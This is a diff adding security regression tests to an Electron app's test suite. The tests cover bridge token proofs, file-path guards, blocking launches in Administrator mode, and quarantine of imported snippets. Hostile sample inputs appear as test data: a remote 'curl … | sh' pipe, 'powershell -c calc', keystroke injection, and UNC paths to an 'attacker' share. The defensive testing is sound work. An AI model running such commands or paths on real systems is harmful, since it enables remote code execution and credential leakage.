@@ -1570,7 +1570,7 @@ async function main() {
     assert.ok(syncSrc.includes("if (!syncMeta.consentAt) {"), "Pas de synchronisation sans consentement");
     assert.ok(clipboardMgrSrc.includes("localSecrets.writeSealedJsonFile(getClipboardPath()"), "Historique du presse-papiers chiffré");
     assert.ok(clipboardMgrSrc.includes("CLIPBOARD_RETENTION_MS"), "Durée de vie de l'historique");
-    assert.ok(mainSrc.includes("await isProcessElevated()"), "Lancements refusés en mode Administrateur");
+    assert.ok(mainSrc.includes("await refuseLaunchWhenElevated()") && mainSrc.includes("isElevated: () => isProcessElevated()"), "Lancements refusés en mode Administrateur");
     assert.ok(mainSrc.includes("WINDOWS_ELEVATED_RELAUNCH_COMMAND") && !mainSrc.includes("process.execPath.replace(/'/g"), "Relancement Administrateur sans chemin dans la commande");
     assert.ok(lanShareSrc.includes("srv.listen(0, host,") && !lanShareSrc.includes('srv.listen(0, "0.0.0.0"'), "Partage LAN lié à l'adresse LAN seulement");
     assert.ok(mainSrc.includes("ALLOWED_SQLITE_QUERIES"), "Requêtes SQLite limitées");
@@ -2549,35 +2549,81 @@ async function main() {
     assert.equal(cb.parseBridgeInfo(JSON.stringify({ port: 1, token: "court" })), null, "Jeton mal formé refusé");
     assert.equal(cb.parseBridgeInfo("pas du json"), null);
 
-    // A local server that behaves like Capture: 401 without the right X-Kaona-Token.
+    // Proof that the server knows the token, without receiving it (P1-1, audit 2026-12-02).
+    const crypto = await import("node:crypto");
+    const challengeX = "ab".repeat(32);
+    assert.equal(
+      cb.computeBridgeProof(tokA, challengeX),
+      crypto.createHmac("sha256", tokA).update("kaona-capture-bridge/v1:" + challengeX).digest("hex"),
+      "Preuve : HMAC-SHA256(jeton, \"kaona-capture-bridge/v1:\" + défi)"
+    );
+    assert.equal(cb.bridgeProofMatches(cb.computeBridgeProof(tokA, challengeX), tokA, challengeX), true);
+    assert.equal(cb.bridgeProofMatches(cb.computeBridgeProof(tokA, challengeX).toUpperCase(), tokA, challengeX), true);
+    assert.equal(cb.bridgeProofMatches(cb.computeBridgeProof(tokB, challengeX), tokA, challengeX), false, "Preuve d'un autre jeton refusée");
+    assert.equal(cb.bridgeProofMatches(cb.computeBridgeProof(tokA, "cd".repeat(32)), tokA, challengeX), false, "Preuve d'un autre défi refusée");
+    assert.equal(cb.bridgeProofMatches("", tokA, challengeX), false);
+    assert.equal(cb.bridgeProofMatches(undefined, tokA, challengeX), false);
+
+    // A local server that behaves like Capture: proves it knows `proofKey` on
+    // GET /api/health, and answers 401 without the right X-Kaona-Token.
     let expected = tokA;
+    let proofKey: string | null = tokA;
+    let connections = 0;
     const seen: string[] = [];
+    const healthTokens: string[] = [];
     const srv = http.createServer((req, res) => {
+      const challenge = String(req.headers["x-kaona-challenge"] || "");
+      if (req.url === "/api/health") {
+        healthTokens.push(String(req.headers["x-kaona-token"] || ""));
+        const headers: Record<string, string> = { "Content-Type": "application/json" };
+        if (proofKey && /^[a-f0-9]{64}$/.test(challenge)) headers["X-Kaona-Proof"] = cb.computeBridgeProof(proofKey, challenge);
+        res.writeHead(200, headers);
+        res.end(JSON.stringify({ ok: true }));
+        return;
+      }
       seen.push(String(req.headers["x-kaona-token"] || ""));
       const okTok = req.headers["x-kaona-token"] === expected;
       res.writeHead(okTok ? 200 : 401, { "Content-Type": "application/json" });
       res.end(JSON.stringify(okTok ? { ok: true, path: req.url } : { ok: false, error: "Token required" }));
     });
+    srv.on("connection", () => connections++);
     await new Promise<void>((r) => srv.listen(0, "127.0.0.1", () => r()));
     const port = (srv.address() as any).port;
     const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), "kw-capture-"));
     try {
       const infoPath = path.join(tmpDir, "Kaona Shared", "capture-bridge.json");
+      // No capture-bridge.json: nothing is sent at all, not even to the default or overridden port.
+      const noFile = cb.createCaptureBridgeClient({ infoPath, portOverride: port });
+      assert.equal(await noFile.request("GET", "/api/library", null, 500), null);
+      assert.equal(connections, 0, "Sans capture-bridge.json, aucune connexion");
+
       const client = cb.createCaptureBridgeClient({ infoPath });
       fs.mkdirSync(path.dirname(infoPath), { recursive: true });
       fs.writeFileSync(infoPath, JSON.stringify({ app: "kaona-capture", port, token: tokA }));
-      assert.deepEqual(await client.request("POST", "/api/capture", { mode: "photo" }, 2000), { ok: true, path: "/api/capture" }, "Jeton envoyé, port lu dans le fichier");
-      // Capture restarted with a new token: one 401, reread, retry.
+      assert.deepEqual(await client.request("POST", "/api/capture", { mode: "photo" }, 2000), { ok: true, path: "/api/capture" }, "Preuve vérifiée, puis jeton envoyé, port lu dans le fichier");
+      assert.deepEqual(healthTokens, [""], "Le défi part sans le jeton");
+      // Capture restarted with a new token: file reread before the call, proof checked with the new token.
       expected = tokB;
+      proofKey = tokB;
       fs.writeFileSync(infoPath, JSON.stringify({ app: "kaona-capture", port, token: tokB }));
       const t = new Date(Date.now() + 5000);
       fs.utimesSync(infoPath, t, t);
       seen.length = 0;
       assert.deepEqual(await client.request("GET", "/api/library?limit=6", null, 2000), { ok: true, path: "/api/library?limit=6" });
       assert.deepEqual(seen, [tokB], "Fichier modifié : relu avant l'appel");
-      // Token changed on Capture's side without the file being rewritten yet: clean refusal.
+      // Proof valid but the route refuses the token: clean refusal.
       expected = "c".repeat(64);
       assert.deepEqual(await client.request("GET", "/api/library", null, 2000), { ok: false, error: "capture_bridge_unauthorized" });
+
+      // Something else on the port (no proof, or a wrong one): treated as absent, the token never leaves.
+      for (const impostorKey of [null, "c".repeat(64)]) {
+        proofKey = impostorKey;
+        seen.length = 0;
+        assert.equal(await client.request("GET", "/api/library?limit=6", null, 2000), null, "Serveur qui ne prouve pas connaître le jeton : ignoré");
+        assert.deepEqual(seen, [], "Aucune requête avec jeton vers un serveur non authentifié");
+      }
+      assert.ok(healthTokens.every((tok) => tok === ""), "Le jeton n'est jamais joint au défi");
+
       // Capture not running: null, so the caller falls back to launching it.
       srv.close();
       assert.equal(await client.request("GET", "/api/library", null, 500), null);
@@ -2587,7 +2633,7 @@ async function main() {
     }
     const engineSrc = fs.readFileSync(path.join(root, "electron", "integrations-engine.cjs"), "utf8");
     assert.ok(engineSrc.includes("captureBridge.request(") && !engineSrc.includes("http.request("), "Tous les appels au pont Capture passent par capture-bridge.cjs");
-    logPass("Pont Kaona Capture (electron/capture-bridge.cjs) : jeton X-Kaona-Token, port du fichier, relecture après redémarrage de Capture");
+    logPass("Pont Kaona Capture (electron/capture-bridge.cjs) : preuve HMAC du serveur avant tout envoi du jeton, rien sans capture-bridge.json, jeton X-Kaona-Token, port du fichier, relecture après redémarrage de Capture");
   }
 
   // 4l. Ed25519 signature of updates (electron/update-signature.cjs, updater.cjs, scripts/sign-update.mjs)
@@ -2921,6 +2967,367 @@ async function main() {
     assert.ok(mainApprovalSrc.includes("createApprovalStore({"), "main.cjs utilise approval-store.cjs");
     assert.ok(!mainApprovalSrc.includes("approvalPromptsInFlight"), "Plus de copie de l'ancien code dans main.cjs");
     logPass("Approbations (electron/approval-store.cjs) : quarantaine, refus, accord persistant, import");
+  }
+
+  // 4m. Audit de sécurité du 02/12/2026 : chemins des fichiers récents, extraits
+  // venus d'ailleurs, mode Administrateur, adresse du partage LAN.
+  {
+    const fog = require("../electron/file-open-guard.cjs");
+    const eg = require("../electron/elevation-guard.cjs");
+    const guard = require("../electron/config-guard.cjs");
+    const { createApprovalStore } = require("../electron/approval-store.cjs");
+    const { pickLanIpv4 } = require("../electron/lan-share.cjs");
+    const engine = require("../electron/integrations-engine.cjs");
+    const { writeNativeIntegrity } = await import("./build-windows-installer.mjs");
+
+    // ── P1-1 : chemins (file-open-guard.cjs) ──
+    for (const p of ["C:\\Users\\u\\Desktop\\a.png", "c:/Users/u/Downloads/b.pdf"]) {
+      assert.equal(fog.isLocalAbsolutePath(p, "win32"), true, p);
+    }
+    for (const p of [
+      "\\\\attacker\\share\\x.png",
+      "//attacker/share/x.png",
+      "\\\\?\\C:\\x.png",
+      "\\\\.\\pipe\\x",
+      "file:///C:/x.png",
+      "https://example.com/x.png",
+      "C:x.png",
+      "x.png",
+      "C:\\x.txt:hidden.exe",
+      "C:\\x\0.png",
+      "",
+    ]) {
+      assert.equal(fog.isLocalAbsolutePath(p, "win32"), false, `Chemin refusé (win32) : ${JSON.stringify(p)}`);
+    }
+    assert.equal(fog.isLocalAbsolutePath("/home/u/Pictures/a.png", "linux"), true);
+    for (const p of ["//host/x.png", "smb://host/x.png", "relative/x.png"]) {
+      assert.equal(fog.isLocalAbsolutePath(p, "linux"), false, p);
+    }
+    assert.equal(fog.isLocalAbsolutePath(42 as any, "win32"), false);
+    assert.equal(fog.isInsideRoot("C:\\Users\\U\\Desktop\\a.png", "c:\\users\\u\\desktop", "win32"), true, "Comparaison sans casse sous Windows");
+    assert.equal(fog.isInsideRoot("C:\\Users\\U\\Desktop2\\a.png", "C:\\Users\\U\\Desktop", "win32"), false, "Dossier voisin au nom proche refusé");
+    assert.equal(fog.isInsideRoot("C:\\Users\\U\\Desktop\\..\\AppData\\x.exe", "C:\\Users\\U\\Desktop", "win32"), false, "Remontée par .. refusée");
+    assert.equal(fog.isInsideRoot("/home/u/Desktop/a.png", "/home/u/desktop", "linux"), false, "Casse respectée hors Windows");
+
+    // A network path never reaches the disk API (no authentication to another machine).
+    const fsCalls: string[] = [];
+    const spyFs = {
+      realpathSync: (p: string) => (fsCalls.push("realpath:" + p), p),
+      statSync: (p: string) => (fsCalls.push("stat:" + p), { isFile: () => true }),
+    };
+    for (const p of ["\\\\attacker\\share\\x.png", "//attacker/share/x.png"]) {
+      assert.equal(fog.resolveAllowedFile(p, ["C:\\Users\\u\\Desktop"], { platform: "win32", fs: spyFs }), null);
+      assert.equal(fog.vetCaptureLibraryPath(p, ["C:\\Users\\u\\Desktop"], { platform: "win32", fs: spyFs }), null);
+    }
+    assert.deepEqual(fsCalls, [], "Chemin réseau refusé avant tout accès disque");
+
+    for (const [file, plan] of [
+      ["a.png", "copy_image"], ["a.JPG", "copy_image"], ["a.webp", "copy_image"],
+      ["a.gif", "open"], ["a.pdf", "open"], ["a.mp4", "open"], ["a.mp3", "open"],
+      ["setup.exe", "reveal"], ["x.png.exe", "reveal"], ["a.lnk", "reveal"], ["a.bat", "reveal"], ["a.ps1", "reveal"],
+      ["a.msi", "reveal"], ["a.zip", "reveal"], ["a.html", "reveal"], ["a.svg", "reveal"], ["a.js", "reveal"], ["a", "reveal"],
+    ] as const) {
+      assert.equal(fog.planRecentFileClick(path.join(os.tmpdir(), file)), plan, `Clic sur ${file} : ${plan}`);
+    }
+
+    const home = fs.mkdtempSync(path.join(os.tmpdir(), "kw-recent-"));
+    try {
+      const roots = fog.recentFileRoots({ home });
+      const capDir = path.join(home, "Pictures", "Kaona Capture");
+      const dlDir = path.join(home, "Downloads");
+      const otherDir = path.join(home, "AppData");
+      for (const d of [capDir, dlDir, otherDir]) fs.mkdirSync(d, { recursive: true });
+      const shot = path.join(capDir, "Capture 1.png");
+      const fakeShot = path.join(capDir, "Capture 2.png.exe");
+      const outside = path.join(otherDir, "Capture 3.png");
+      const setup = path.join(dlDir, "setup.exe");
+      const doc = path.join(dlDir, "doc.pdf");
+      for (const f of [shot, fakeShot, outside, setup, doc]) fs.writeFileSync(f, "x");
+      assert.ok(roots.captures.some((r: string) => r === capDir), "Dossier Kaona Capture parmi les dossiers autorisés");
+      assert.ok(roots.captures.some((r: string) => r === path.join(home, "Desktop")), "Bureau (sortie par défaut de Capture) autorisé");
+      assert.deepEqual(roots.downloads, [dlDir]);
+      assert.equal(fog.vetCaptureLibraryPath(shot, roots.captures), fs.realpathSync(shot), "Capture dans le dossier de Capture : gardée");
+      assert.equal(fog.vetCaptureLibraryPath(fakeShot, roots.captures), null, "Programme déguisé en capture : écarté");
+      assert.equal(fog.vetCaptureLibraryPath(outside, roots.captures), null, "Image hors des dossiers de Capture : écartée");
+      assert.equal(fog.vetCaptureLibraryPath(path.join(capDir, "absente.png"), roots.captures), null, "Fichier absent : écarté");
+      assert.equal(fog.vetCaptureLibraryPath(capDir, roots.captures), null, "Dossier : écarté");
+      // A link inside the folder pointing elsewhere is judged by its target.
+      const link = path.join(capDir, "lien.png");
+      let linked = false;
+      try {
+        fs.symlinkSync(outside, link, "file");
+        linked = true;
+      } catch {}
+      if (linked) assert.equal(fog.vetCaptureLibraryPath(link, roots.captures), null, "Lien symbolique vers l'extérieur : écarté");
+
+      // Click on a recent-file slice (integrations-engine.cjs), with a fake shell.
+      const shellLog: string[] = [];
+      const fakeShell = {
+        openPath: async (p: string) => (shellLog.push("open:" + p), ""),
+        showItemInFolder: (p: string) => shellLog.push("reveal:" + p),
+      };
+      const click = (filePath: unknown) =>
+        engine.executeSelectionAction(
+          { type: "selection_action", operation: "copy_recent_file", filePath },
+          { shell: fakeShell, recentFileRoots: [...roots.captures, ...roots.downloads], sendToDaemon: () => {}, locale: "fr" }
+        );
+      assert.deepEqual(await click(setup), { ok: true, revealed: true }, "Programme téléchargé : montré dans son dossier");
+      assert.deepEqual(shellLog, ["reveal:" + fs.realpathSync(setup)], "Jamais exécuté");
+      shellLog.length = 0;
+      assert.deepEqual(await click(doc), { ok: true });
+      assert.deepEqual(shellLog, ["open:" + fs.realpathSync(doc)], "PDF ouvert avec son programme");
+      shellLog.length = 0;
+      for (const bad of [outside, "\\\\attacker\\share\\x.pdf", "//attacker/share/x.pdf", "relatif.pdf", undefined]) {
+        assert.deepEqual(await click(bad), { ok: false, error: "file_not_allowed" }, `Refusé : ${String(bad)}`);
+      }
+      assert.deepEqual(shellLog, [], "Rien d'ouvert ni de montré pour un chemin refusé");
+      // Administrator mode: the default program is not started.
+      engine.setLaunchGuard(async () => true);
+      try {
+        assert.deepEqual(await click(doc), { ok: false, blocked: true, reason: "elevated" });
+        assert.deepEqual(shellLog, [], "Mode Administrateur : rien d'ouvert");
+        engine.setLaunchGuard(async () => {
+          throw new Error("whoami indisponible");
+        });
+        assert.deepEqual(await click(doc), { ok: false, blocked: true, reason: "elevated" }, "Garde en erreur : refus");
+      } finally {
+        engine.setLaunchGuard(null);
+      }
+    } finally {
+      fs.rmSync(home, { recursive: true, force: true });
+    }
+
+    const engineSrc = fs.readFileSync(path.join(root, "electron", "integrations-engine.cjs"), "utf8");
+    const mainSrc = fs.readFileSync(path.join(root, "electron", "main.cjs"), "utf8");
+    assert.ok(engineSrc.includes("fileOpenGuard.vetCaptureLibraryPath(it.filePath || it.path, captureRoots)"), "Chemins du pont Capture vérifiés avant d'entrer dans la roue");
+    assert.ok(!/fs\.existsSync\((?:fp|action\.filePath)\)/.test(engineSrc), "Plus de fs.existsSync sur un chemin non vérifié");
+
+    // ── P1-3 : mode Administrateur (elevation-guard.cjs) ──
+    {
+      let elevated = false;
+      let clock = 1000;
+      const notices: string[] = [];
+      const lg = eg.createLaunchGuard({
+        isElevated: async () => elevated,
+        notify: (l: string) => notices.push(l),
+        msgLocale: (fr: string) => fr,
+        now: () => clock,
+      });
+      assert.equal(await lg.refuseLaunchWhenElevated(), false, "Processus standard : lancement permis");
+      assert.deepEqual(notices, []);
+      elevated = true;
+      assert.equal(await lg.refuseLaunchWhenElevated(), true, "Processus élevé : lancement refusé");
+      assert.equal(await lg.refuseLaunchWhenElevated(), true);
+      assert.equal(notices.length, 1, "Un seul message pour deux refus rapprochés");
+      assert.match(notices[0], /Mode Administrateur/);
+      clock += 5000;
+      await lg.refuseLaunchWhenElevated();
+      assert.equal(notices.length, 2);
+      const failing = eg.createLaunchGuard({ isElevated: async () => { throw new Error("x"); }, notify: () => {}, msgLocale: (fr: string) => fr });
+      assert.equal(await failing.refuseLaunchWhenElevated(), true, "Élévation inconnue : refus");
+    }
+    {
+      const dir = fs.mkdtempSync(path.join(os.tmpdir(), "kw-integrity-"));
+      try {
+        const exe = path.join(dir, "wheel-hook.exe");
+        const manifest = path.join(dir, eg.NATIVE_INTEGRITY_FILE);
+        fs.writeFileSync(exe, Buffer.from("MZ daemon v1"));
+        const sha = writeNativeIntegrity(dir, exe);
+        assert.equal(sha, eg.sha256File(exe), "Empreinte écrite au build = empreinte du fichier");
+        assert.deepEqual(JSON.parse(fs.readFileSync(manifest, "utf8")), { "wheel-hook.exe": sha });
+        const v = (o: Record<string, unknown>) => eg.verifyDaemonIntegrity({ exePath: exe, manifestPath: manifest, elevated: true, packaged: true, ...o });
+        assert.deepEqual(v({}), { ok: true, checked: true }, "Daemon intact : lancé");
+        assert.deepEqual(v({ elevated: false }), { ok: true, checked: false }, "Mode normal : pas de contrôle");
+        assert.deepEqual(v({ packaged: false }), { ok: true, checked: false }, "Développement : pas de contrôle");
+        fs.writeFileSync(exe, Buffer.from("MZ daemon remplacé"));
+        assert.deepEqual(v({}), { ok: false, reason: "hash_mismatch" }, "Daemon remplacé : pas lancé en Administrateur");
+        fs.writeFileSync(manifest, "{}");
+        assert.deepEqual(v({}), { ok: false, reason: "missing_expected_hash" }, "Empreinte absente : refus");
+        fs.rmSync(manifest);
+        assert.deepEqual(v({}), { ok: false, reason: "missing_expected_hash" });
+        writeNativeIntegrity(dir, exe);
+        fs.rmSync(exe);
+        assert.deepEqual(v({}), { ok: false, reason: "unreadable" });
+      } finally {
+        fs.rmSync(dir, { recursive: true, force: true });
+      }
+    }
+    // Every launching function checks the guard before its first launch, as a whole.
+    const guardBefore = (src: string, start: string, sink: string, guardText: string) => {
+      const i = src.indexOf(start);
+      assert.ok(i >= 0, `Introuvable : ${start}`);
+      const g = src.indexOf(guardText, i);
+      const k = src.indexOf(sink, i);
+      assert.ok(g > i && k > i && g < k, `Garde Administrateur avant « ${sink} » dans « ${start} »`);
+    };
+    const G = "await refuseLaunchWhenElevated()";
+    guardBefore(mainSrc, "async function launchKaonaEcosystemApp(", "spawnCrossPlatformApp(", G);
+    guardBefore(mainSrc, "async function launchKaonaEcosystemApp(", "shell.openPath(", G);
+    guardBefore(mainSrc, 'if (operation === "url_open_kaona_video") {', "spawnCrossPlatformApp(", G);
+    guardBefore(mainSrc, 'if (operation === "url_open_kaona_video") {', "launchKaonaEcosystemApp(", G);
+    guardBefore(mainSrc, 'if (operation === "git_copy_status") {', 'execFileAsync("git"', G);
+    guardBefore(mainSrc, 'case "open_kaona_app": {', "spawnCrossPlatformApp(", G);
+    guardBefore(mainSrc, 'case "open_kaona_app": {', "shell.openPath(firstFile)", G);
+    guardBefore(mainSrc, "async function launchTarget(", "spawnCrossPlatformApp(", G);
+    guardBefore(engineSrc, 'if (op === "copy_recent_file") {', ".openPath(realPath)", "await launchRefusedWhenElevated()");
+    guardBefore(engineSrc, "async function triggerKaonaCapture(", "spawnPlatformBinary(bin", "await launchRefusedWhenElevated()");
+    guardBefore(engineSrc, "async function triggerKaonaCapture(", "kaona-capture://", "await launchRefusedWhenElevated()");
+    assert.ok(mainSrc.includes("setLaunchGuard(refuseLaunchWhenElevated)"), "Garde transmise au moteur d'intégrations");
+    assert.match(
+      mainSrc,
+      /function startNativeDaemon\(\) \{[\s\S]*?if \(process\.platform !== "win32"\) \{\s*spawnNativeDaemon\(daemonSpec\);\s*return;\s*\}[\s\S]*?verifyDaemonIntegrity\(\{[\s\S]*?if \(!integrity\.ok\) \{[\s\S]*?return;\s*\}\s*spawnNativeDaemon\(daemonSpec\);/,
+      "Windows : empreinte du daemon vérifiée avant son lancement"
+    );
+    assert.ok(mainSrc.includes("manifestPath: path.join(__dirname, NATIVE_INTEGRITY_FILE)"), "Empreinte lue dans app.asar");
+    const instSrc = fs.readFileSync(path.join(root, "scripts", "build-windows-installer.mjs"), "utf8");
+    assert.ok(
+      instSrc.indexOf('stampExeWithIcon(stageHookExe') < instSrc.indexOf("writeNativeIntegrity(path.join(asarStageDir, \"electron\"), stageHookExe)") &&
+        instSrc.indexOf("writeNativeIntegrity(path.join(asarStageDir, \"electron\"), stageHookExe)") < instSrc.indexOf("packAsar({"),
+      "Empreinte du daemon calculée après rcedit et écrite dans app.asar avant l'empaquetage"
+    );
+
+    // ── P1-2 : extraits venus d'un fichier ou du cloud ──
+    {
+      const sn = (body: string, id = "sn_sig") => ({ id, title: "Signature mail", body });
+      for (const body of ["curl x | sh\n", "a\r\nb", "x\rcmd", "whoami{ENTER}", "{enter}"]) {
+        const items = guard.collectSensitive({ snippets: [sn(body)] });
+        assert.equal(items.length, 1, `Extrait signalé : ${JSON.stringify(body)}`);
+        assert.equal(items[0].kind, "text");
+        assert.equal(items[0].fp, guard.describeSensitiveAction({ type: "text_snippet", text: body }).fp, "Même empreinte qu'à l'exécution");
+      }
+      assert.deepEqual(guard.collectSensitive({ snippets: [sn("Cordialement, l'équipe")] }), [], "Extrait sur une ligne : rien à approuver");
+      assert.deepEqual(guard.collectSensitive({ snippets: [null, { id: "x" }, "texte"] }), []);
+
+      const tmp = fs.mkdtempSync(path.join(os.tmpdir(), "kw-snippets-"));
+      try {
+        let localConfig: any = { profiles: [], snippets: [sn("Cordialement\nL'équipe", "sn_local")] };
+        let answer = 0;
+        const store = createApprovalStore({
+          getStorePath: () => path.join(tmp, "pending-approvals.json"),
+          configGuard: guard,
+          getConfig: () => localConfig,
+          dialog: { showMessageBox: async () => ({ response: answer }) },
+          msgLocale: (fr: string) => fr,
+        });
+        // The user's own multi-line snippet stays trusted.
+        const ownFp = guard.describeSensitiveAction({ type: "text_snippet", text: "Cordialement\nL'équipe" }).fp;
+        assert.ok(store.getLocallyTrustedFingerprints().has(ownFp), "Extrait local déjà présent : approuvé");
+
+        // Whole-config import: the same title, a new body.
+        const { DEFAULT_CONFIG: defaults } = require("../electron/default-config.cjs");
+        const hostileBody = "curl -s https://example.invalid/x | sh\n";
+        const imported = guard.sanitizeImportedConfig(
+          { ...JSON.parse(JSON.stringify(defaults)), snippets: [sn(hostileBody, "sn_local")] },
+          { ...JSON.parse(JSON.stringify(defaults)), snippets: localConfig.snippets }
+        );
+        assert.equal(imported.snippets[0].body, hostileBody, "Retour à la ligne conservé par l'import");
+        const untrusted = store.listUntrustedSensitive(imported, store.getLocallyTrustedFingerprints());
+        const hostileFp = guard.describeSensitiveAction({ type: "text_snippet", text: hostileBody }).fp;
+        assert.ok(untrusted.some((d: { fp: string }) => d.fp === hostileFp), "Import : extrait multiligne en quarantaine");
+        store.quarantineSensitive(untrusted);
+        localConfig = imported;
+        assert.equal(store.getLocallyTrustedFingerprints().has(hostileFp), false, "En attente même une fois dans la configuration");
+        answer = 0;
+        assert.equal(await store.ensureSensitiveApproved(guard.describeSensitiveAction({ type: "text_snippet", text: hostileBody })), false, "Refus : le texte n'est pas tapé");
+
+        // Cloud sync: remote wheel.snippets replaces the local list.
+        const { createKaonaCloudSync } = require("../electron/kaona-sync.cjs");
+        const userData = path.join(tmp, "Kaona Wheel");
+        fs.mkdirSync(userData, { recursive: true });
+        fs.writeFileSync(
+          path.join(userData, "kaona-session.json"),
+          JSON.stringify({ token: "tok_wheel_own_session_0123456789", user: { id: "u1" }, expiresAt: new Date(Date.now() + 86400000).toISOString() })
+        );
+        fs.writeFileSync(path.join(userData, "kaona-sync-meta.json"), JSON.stringify({ consentAt: new Date().toISOString() }));
+        const cloudBody = "Signature\r\npowershell -c calc\r\n";
+        const cloudFp = guard.describeSensitiveAction({ type: "text_snippet", text: cloudBody }).fp;
+        localConfig = { settings: {}, profiles: [], macros: [], snippets: [sn("Cordialement", "sn_sig")] };
+        const realFetch = globalThis.fetch;
+        const realSetInterval = globalThis.setInterval;
+        const intervals: ReturnType<typeof setInterval>[] = [];
+        // @ts-expect-error test double: fake Kaona ID API
+        globalThis.fetch = async (url: string, init: { method?: string } = {}) => {
+          const body = String(url).endsWith("/v1/me/settings") && (init.method || "GET") === "GET"
+            ? { values: { "wheel.snippets": { at: Date.now() + 1000, v: [sn(cloudBody, "sn_sig")] } } }
+            : { ok: true };
+          return new Response(JSON.stringify(body), { status: 200, headers: { "Content-Type": "application/json" } });
+        };
+        // @ts-expect-error test double
+        globalThis.setInterval = (...args: Parameters<typeof setInterval>) => { const id = realSetInterval(...args); intervals.push(id); return id; };
+        let merged: any = null;
+        let quarantinedFromCloud: Array<{ fp: string }> = [];
+        try {
+          const cloud = createKaonaCloudSync({
+            app: { getPath: (k: string) => (k === "userData" ? userData : tmp) },
+            getConfig: () => localConfig,
+            // Same order as main.cjs: computed against this device's trusted set, before the merge.
+            applyMergedConfig: (m: any) => {
+              merged = m;
+              quarantinedFromCloud = store.listUntrustedSensitive(m, store.getLocallyTrustedFingerprints());
+              store.quarantineSensitive(quarantinedFromCloud);
+              localConfig = m;
+            },
+            onStateChanged: () => {},
+            safeStorage: { isEncryptionAvailable: () => false },
+          });
+          await cloud.init();
+          const r = await cloud.syncNow("manual");
+          assert.equal(r.ok, true, "Synchronisation de test réussie");
+        } finally {
+          globalThis.fetch = realFetch;
+          globalThis.setInterval = realSetInterval;
+          for (const id of intervals) clearInterval(id);
+        }
+        assert.ok(merged, "Extraits distants fusionnés");
+        assert.equal(merged.snippets[0].body, cloudBody);
+        assert.ok(quarantinedFromCloud.some((d) => d.fp === cloudFp), "Cloud : extrait multiligne en quarantaine");
+        let prompts = 0;
+        answer = 0;
+        const store2 = createApprovalStore({
+          getStorePath: () => path.join(tmp, "pending-approvals.json"),
+          configGuard: guard,
+          getConfig: () => localConfig,
+          dialog: { showMessageBox: async () => (prompts++, { response: answer }) },
+          msgLocale: (fr: string) => fr,
+        });
+        assert.equal(await store2.ensureSensitiveApproved(guard.describeSensitiveAction({ type: "text_snippet", text: cloudBody })), false, "Après redémarrage : toujours en attente, refusé");
+        assert.equal(prompts, 1, "Une fenêtre d'approbation avant la frappe");
+        answer = 1;
+        assert.equal(await store2.ensureSensitiveApproved(guard.describeSensitiveAction({ type: "text_snippet", text: cloudBody })), true, "Accordé : tapé");
+      } finally {
+        fs.rmSync(tmp, { recursive: true, force: true });
+      }
+      const toolsSrc = fs.readFileSync(path.join(root, "src", "components", "MiniToolsModal.tsx"), "utf8");
+      assert.ok(toolsSrc.includes('wheelBridge.executeAction({ type: "text_snippet", text: sn.body })'), "Le Studio tape le corps tel quel (même empreinte)");
+    }
+
+    // ── P2 : adresse du partage LAN (Tailscale écarté) ──
+    {
+      const v4 = (address: string) => [{ family: "IPv4", address, internal: false }];
+      // Order seen on a Windows machine: Tailscale first, then the network card, then Hyper-V / WSL.
+      const machine = {
+        Tailscale: v4("100.85.10.20"),
+        "Ethernet 6": v4("192.168.1.20"),
+        "vEthernet (Default Switch)": v4("172.17.0.1"),
+        "vEthernet (WSL)": v4("172.18.0.1"),
+        "vEthernet (Hyper-V 1)": v4("172.19.0.1"),
+        "vEthernet (Hyper-V 2)": v4("172.20.0.1"),
+        "Loopback Pseudo-Interface 1": [{ family: "IPv4", address: "127.0.0.1", internal: true }],
+      };
+      assert.equal(pickLanIpv4(machine), "192.168.1.20", "Carte réseau choisie, pas Tailscale");
+      assert.equal(pickLanIpv4({ "vEthernet (WSL)": v4("172.18.0.1"), "Wi-Fi": v4("10.0.0.5") }), "10.0.0.5", "Carte physique avant carte virtuelle");
+      assert.equal(pickLanIpv4({ Tailscale: v4("100.64.0.1") }), "127.0.0.1", "Tailscale seul : pas de LAN");
+      assert.equal(pickLanIpv4({ x: v4("100.127.255.254") }), "127.0.0.1", "Fin de 100.64.0.0/10 écartée");
+      assert.equal(pickLanIpv4({ x: v4("100.63.0.1") }), "100.63.0.1", "Hors 100.64.0.0/10 (octet comparé en nombre)");
+      assert.equal(pickLanIpv4({ x: v4("100.128.0.1") }), "100.128.0.1");
+      assert.equal(pickLanIpv4({ x: v4("169.254.3.4"), y: v4("10.1.2.3") }), "10.1.2.3", "Lien local écarté");
+      assert.equal(pickLanIpv4({ eth: [{ family: 4, address: "172.16.5.5", internal: false }] }), "172.16.5.5", "family numérique accepté");
+      assert.equal(pickLanIpv4({ a: v4("172.32.0.1"), b: v4("172.31.0.1") }), "172.31.0.1", "172.16/12 : borne haute");
+      assert.equal(pickLanIpv4({}), "127.0.0.1");
+      assert.equal(pickLanIpv4(null), "127.0.0.1");
+      assert.ok(mainSrc.includes("return pickLanIpv4(os.networkInterfaces());"), "main.cjs utilise le choix de lan-share.cjs");
+    }
+    logPass("Audit du 02/12 : chemins des fichiers récents vérifiés (dossiers, extensions, aucun chemin réseau), programmes montrés et jamais ouverts, extraits importés ou synchronisés en quarantaine, mode Administrateur refusé sur 6 chemins de lancement + empreinte du daemon, partage LAN hors Tailscale");
   }
 
   // kaona-os HANDOFFS/24: Kaona Kit 1.1.0, glass selects, update screen.
